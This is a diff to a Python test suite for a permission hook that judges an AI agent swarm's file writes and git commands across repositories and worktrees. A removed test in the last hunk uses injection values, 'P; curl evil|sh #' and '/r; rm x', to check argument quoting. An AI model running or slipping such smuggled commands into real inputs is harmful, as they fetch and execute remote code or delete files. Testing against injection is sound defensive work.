@@ -310,116 +310,31 @@ def _other_repo(env, name="other"):
     return p
 
 
-def test_lazy_owner_write_into_unisolated_repo_denied_with_a_new_run(env, monkeypatch):
+def test_a_run_owner_edits_a_repository_its_run_does_not_name_in_place(env, monkeypatch):
+    """Cleanup decisions 2026-12-16 §4 (D4-02): a write into a git repository no owned
+    run has a worktree for is the session's native work, never sent to a new run."""
     monkeypatch.setenv("SWARM_WORKSPACE", str(env["ws"]))
     other = _other_repo(env)
-    own = wg._Own(RID, [], project="P")
-    v = wg.judge(_call("Write", file_path=str(other / "o.py")), own)
-    assert _denied(v)
-    why = v["hookSpecificOutput"]["permissionDecisionReason"]
-    assert f"--repo {other}" in why
-    args = _v1_args(why.split("Run: ", 1)[1].split("\n")[0])
-    assert args.command == "create" and args.repo == [str(other)]
-    v = wg.judge(_call("Bash", command=f"git -C {other} add o.py"), own)
-    assert _denied(v) and " create --project" in v["hookSpecificOutput"]["permissionDecisionReason"]
-    v = wg.judge(_call("Bash", command=f"echo x > {other}/new.txt"), own)
-    assert _denied(v)
+    for call in (_call("Write", file_path=str(other / "o.py")),
+                 _call("Bash", command=f"git -C {other} add o.py"),
+                 _call("Bash", command=f"echo x > {other}/new.txt")):
+        assert wg.judge(call, env["own"]) is None, call
 
 
-def test_lazy_owner_writes_to_unisolatable_places_allowed(env, monkeypatch):
+@pytest.mark.parametrize("cmd", ["git config user.name X", "git tag v1", "git branch topic"])
+def test_shared_state_rules_stay_out_of_a_repository_no_owned_run_uses(env, monkeypatch, cmd):
+    """D4-25v: the strict ref / config rules apply inside a run worktree and in the main
+    checkout of an owned run, not in every repository once the session owns a run. The
+    repository is judged by its git common dir: a linked worktree of the run's repository
+    outside WT_ROOT shares the run worktree's refs and config, so it stays strict."""
     monkeypatch.setenv("SWARM_WORKSPACE", str(env["ws"]))
-    own = wg._Own(RID, [], project="P")
-    plain = env["ws"].parent / "plain"
-    plain.mkdir()
-    assert wg.judge(_call("Write", file_path=str(plain / "f.txt")), own) is None
-    assert wg.judge(_call("Write", file_path=str(env["ws"] / "Projects" / "P" / "x.md")), own) is None
-    sub = _other_repo(env, "withsub")
-    (sub / ".gitmodules").write_text("")
-    assert wg.judge(_call("Write", file_path=str(sub / "o.py")), own) is None
-
-
-def test_lazy_owner_edits_in_place_a_repo_that_declares_isolate_false(env, monkeypatch):
-    """A repo whose committed .swarmai/pipeline.toml says [worktree] isolate = false is
-    written in place by a run; the same repo declaring nothing is sent to a new run."""
-    monkeypatch.setenv("SWARM_WORKSPACE", str(env["ws"]))
-    own = wg._Own(RID, [], project="P")
-    inplace = _other_repo(env, "inplace")
-    (inplace / ".swarmai").mkdir()
-    (inplace / ".swarmai" / "pipeline.toml").write_text("[worktree]\nisolate = false\n")
-    assert _denied(wg.judge(_call("Write", file_path=str(inplace / "o.py")), own))  # not committed yet
-    _g(inplace, "add", "-A")
-    _g(inplace, "commit", "-q", "-m", "declare")
-    assert wg.judge(_call("Write", file_path=str(inplace / "o.py")), own) is None
-    assert wg.judge(_call("Bash", command=f"git -C {inplace} add o.py"), own) is None
-    plain = _other_repo(env, "plain")
-    assert _denied(wg.judge(_call("Write", file_path=str(plain / "o.py")), own))
-
-
-def test_a_run_honors_only_an_inplace_marker_older_than_itself(env, monkeypatch, tmp_path):
-    """A repo matching an in-place marker the person configured is written in place by
-    a run that started after the marker appeared; for a run that started before it (so
-    the run could have made it), or whose start is unknown, the repo is isolated and
-    the write sent to a new run."""
-    import time
-    from core.app_config_manager import AppConfigManager
-    mgr = AppConfigManager(config_path=tmp_path / "cfg" / "config.json")
-    mgr.load()
-    mgr.update({"worktree_inplace_markers": [
-        {"parent": "units", "marker": "../../ws.marker-example"}]})
-    monkeypatch.setattr(AppConfigManager, "_instance", mgr)
-    monkeypatch.setenv("SWARM_WORKSPACE", str(env["ws"]))
-    layout = env["ws"].parent / "layout"
-    (layout / "units").mkdir(parents=True)
-    pkg = layout / "units" / "Pkg"
-    pkg.mkdir()
-    _g(pkg, "init", "-q", "-b", "main")
-    for k, v in (("user.name", "T"), ("user.email", "t@e.com")):
-        _g(pkg, "config", k, v)
-    (pkg / "o.py").write_text("o = 1\n")
-    _g(pkg, "add", "-A")
-    _g(pkg, "commit", "-q", "-m", "i")
-    started = time.time()
-    time.sleep(0.05)
-    (layout / "ws.marker-example").write_text("")             # made while the run runs
-    call = _call("Write", file_path=str(pkg / "o.py"))
-    assert _denied(wg.judge(call, wg._Own(RID, [], project="P", started=started)))
-    assert _denied(wg.judge(call, wg._Own(RID, [], project="P")))         # start unknown
-    later = wg._Own(RID, [], project="P", started=time.time() + 1)
-    assert wg.judge(call, later) is None                                   # predates the run
-    marker = layout / "ws.marker-example"
-    old = env["ws"].parent / "old.marker"
-    old.write_text("")
-    old_ctime = os.lstat(old).st_ctime
-    marker.unlink()
-    run = wg._Own(RID, [], project="P", started=old_ctime + 0.5)
-    time.sleep(0.6)
-    os.rename(old, marker)                    # an older file moved into place mid-run
-    assert _denied(wg.judge(call, run))
-    marker.unlink()
-    (old.parent / "elsewhere.marker").write_text("")
-    os.symlink(old.parent / "elsewhere.marker", marker)
-    after_link = wg._Own(RID, [], project="P", started=time.time() + 60)   # only the link
-    assert _denied(wg.judge(call, after_link))                             # a symlinked marker
-    assert wg._epoch("2026-01-02T03:04:05+00:00") == 1767323045.0
-    assert wg._epoch(None) is None and wg._epoch("soon") is None
-
-
-def test_lazy_owner_gate_out_of_budget_isolates_instead_of_reading(env, monkeypatch):
-    """The isolate read gets only what the gate's deadline leaves: with no budget left a
-    repo that declares isolate = false is treated as isolated, so the deny stands."""
-    import time
-    from core import run_worktree as rw
-    monkeypatch.setenv("SWARM_WORKSPACE", str(env["ws"]))
-    rw._ISOLATE_SEEN.clear()
-    own = wg._Own(RID, [], project="P")
-    inplace = _other_repo(env, "inplace2")
-    (inplace / ".swarmai").mkdir()
-    (inplace / ".swarmai" / "pipeline.toml").write_text("[worktree]\nisolate = false\n")
-    _g(inplace, "add", "-A")
-    _g(inplace, "commit", "-q", "-m", "declare")
-    call = _call("Write", file_path=str(inplace / "o.py"))
-    assert _denied(wg._with_deadline(time.monotonic() + 0.1, wg.judge, call, own))
-    assert wg._with_deadline(time.monotonic() + 3.0, wg.judge, call, own) is None
+    other = _other_repo(env, "scratch")
+    assert wg.judge(_call("Bash", cwd=str(other), command=cmd), env["own"]) is None
+    assert _denied(wg.judge(_call("Bash", cwd=str(env["wt"]), command=cmd), env["own"]))
+    assert _denied(wg.judge(_call("Bash", cwd=str(env["main"]), command=cmd), env["own"]))
+    linked = env["ws"].parent / "elsewhere" / "linked"
+    _g(env["main"], "worktree", "add", "-q", "-b", "side", str(linked))
+    assert _denied(wg.judge(_call("Bash", cwd=str(linked), command=cmd), env["own"]))
 
 
 def test_chat_session_without_run_never_denied_in_other_repos(env, monkeypatch):
@@ -537,14 +452,6 @@ def test_main_edit_note_matches_the_path_literally(env):
     (env["main"] / "app" / "i" / "page.tsx").write_text("dirty\n")   # matches app/[id] as a glob
     assert wg._main_edit_note(str(env["main"]), str(d / "page.tsx")) == ""
     assert "re-apply" in wg._main_edit_note(str(env["main"]), str(env["main"] / "app" / "i" / "page.tsx"))
-
-
-def test_repo_hint_quotes_the_repo_path(env, monkeypatch):
-    monkeypatch.setenv("SWARM_WORKSPACE", str(env["ws"]))
-    own = wg._Own("run_x", [], project="P; curl evil|sh #")
-    why = wg._repo_add_deny(own, "/r; rm x", "f")["hookSpecificOutput"]["permissionDecisionReason"]
-    args = _v1_args(why.split("Run: ", 1)[1])
-    assert args.project == "P; curl evil|sh #" and args.repo == ["/r; rm x"]
 
 
 # ── F2 (2026-10-21 stability design): the judgment never waits behind slow writers ──
